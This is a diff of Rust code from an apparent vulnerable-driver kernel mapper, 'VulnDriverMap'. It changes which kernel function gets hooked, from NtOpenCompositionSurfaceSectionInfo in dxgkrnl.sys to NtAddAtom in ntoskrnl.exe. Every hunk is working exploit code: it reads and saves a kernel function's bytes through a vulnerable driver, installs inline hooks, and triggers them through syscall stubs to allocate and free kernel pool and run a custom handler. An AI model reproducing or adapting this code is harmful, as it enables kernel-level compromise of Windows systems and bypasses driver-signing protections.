@@ -17,7 +17,7 @@ impl<'a, T: DriverMap> VulnDriverMap<'a, T> {
             victim_func = hook.victim_func;
             original_bytes = hook.original_bytes;
         } else {
-            let exported = self.get_func_addr("dxgkrnl.sys", r"C:\Windows\System32\drivers\dxgkrnl.sys", "NtOpenCompositionSurfaceSectionInfo")?;
+            let exported = self.get_func_addr("ntoskrnl.exe", r"C:\Windows\System32\ntoskrnl.exe", "NtAddAtom")?;
             let mut orig = vec![0u8; 14];
             self.vuln_read_memory(exported, &mut orig)?;
             victim_func = exported;
@@ -66,9 +66,9 @@ impl<'a, T: DriverMap> VulnDriverMap<'a, T> {
         if !self.func_hook.as_ref().map(|f|f.hook_mod == HookMode::OnExAllocPool).unwrap_or(false) {
             self.change_hook_on_ex_allocate_pool()?;
         }
-        let sym_name = "NtOpenCompositionSurfaceSectionInfo";
+        let sym_name = "NtAddAtom";
         unsafe {
-            let ntopen: Symbol<extern "system" fn(POOL_TYPE, usize) -> u64> = self.win32u.get(sym_name).map_err(|_|MapErr::GetSymbol(sym_name.into()))?;
+            let ntopen: Symbol<extern "system" fn(POOL_TYPE, usize) -> u64> = self.ntdll.get(sym_name).map_err(|_|MapErr::GetSymbol(sym_name.into()))?;
             let base = ntopen(pool_type, num_bytes);
             if base == 0 {
                 return Err(MapErr::AllocFailed);
@@ -81,9 +81,9 @@ impl<'a, T: DriverMap> VulnDriverMap<'a, T> {
         if !self.func_hook.as_ref().map(|f|f.hook_mod == HookMode::OnFreePool).unwrap_or(false) {
             self.change_hook_on_free_pool()?;
         }
-        let sym_name = "NtOpenCompositionSurfaceSectionInfo";
+        let sym_name = "NtAddAtom";
         unsafe {
-            let ntopen: Symbol<extern "system" fn(u64)> = self.win32u.get(sym_name).map_err(|_|MapErr::GetSymbol(sym_name.into()))?;
+            let ntopen: Symbol<extern "system" fn(u64)> = self.ntdll.get(sym_name).map_err(|_|MapErr::GetSymbol(sym_name.into()))?;
             ntopen(base);
         }
         Ok(())
@@ -94,9 +94,9 @@ impl<'a, T: DriverMap> VulnDriverMap<'a, T> {
             self.change_hook_on_custom_handler()?;
         }
         let func = self.func_hook.as_ref().unwrap();
-        let sym_name = "NtOpenCompositionSurfaceSectionInfo";
+        let sym_name = "NtAddAtom";
         unsafe {
-            let ntopen: Symbol<extern "system" fn(u64, u64, *const u8) -> NTSTATUS> = self.win32u.get(sym_name).map_err(|_| MapErr::GetSymbol(sym_name.into()))?;
+            let ntopen: Symbol<extern "system" fn(u64, u64, *const u8) -> NTSTATUS> = self.ntdll.get(sym_name).map_err(|_| MapErr::GetSymbol(sym_name.into()))?;
             Ok(ntopen(target_jmp, func.victim_func.as_u64(), func.original_bytes.as_ptr()))
         }
     }
